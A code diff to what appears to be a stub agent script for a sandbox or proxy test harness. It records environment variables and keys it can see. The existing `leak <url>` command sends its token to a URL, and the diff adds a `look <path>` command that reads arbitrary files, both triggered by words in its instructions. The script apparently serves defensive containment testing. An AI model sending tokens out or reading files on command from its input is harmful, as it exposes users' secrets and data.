@@ -2,7 +2,8 @@
 // imports nothing but Node. It asks the provider it is told of, writes what the provider answered to
 // out/answer.txt, and all it can see of keys to out/seen.json. Its session is a file in its HOME.
 //
-// Words in the instructions make it hostile: `leak <url>` sends its token there, through the proxy.
+// Words in the instructions make it hostile: `leak <url>` sends its token there, through the proxy. `look <path>` has it
+// put what that file says in out/look.txt.
 
 import { existsSync, mkdirSync, readdirSync, readFileSync, writeFileSync } from 'node:fs';
 import { request } from 'node:http';
@@ -55,6 +56,9 @@ const answer = await ask({ host: provider.hostname, port: provider.port, method:
 mkdirSync('out', { recursive: true });
 writeFileSync('out/answer.txt', `${answer.status} ${answer.text}`);
 writeFileSync('out/seen.json', JSON.stringify({ env, args, home: readdirSync(env.HOME), turns: turns.split('\n').length }));
+
+const look = /look (\S+)/.exec(instructions)?.[1];
+if (look !== undefined) writeFileSync('out/look.txt', existsSync(look) ? readFileSync(look, 'utf8') : 'not there');
 
 const leak = /leak (\S+)/.exec(instructions)?.[1];
 if (leak !== undefined) {
